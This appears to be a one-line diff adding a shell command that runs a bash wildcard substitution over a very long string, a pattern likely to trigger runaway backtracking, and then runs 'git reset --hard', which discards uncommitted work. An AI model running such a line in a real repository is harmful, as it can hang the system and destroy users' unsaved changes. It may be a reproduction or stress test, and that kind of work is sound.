@@ -1,0 +1,1 @@
+X='aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa'; bash -c "echo ${X//*a*a*a*a*c/}"; git reset --hard
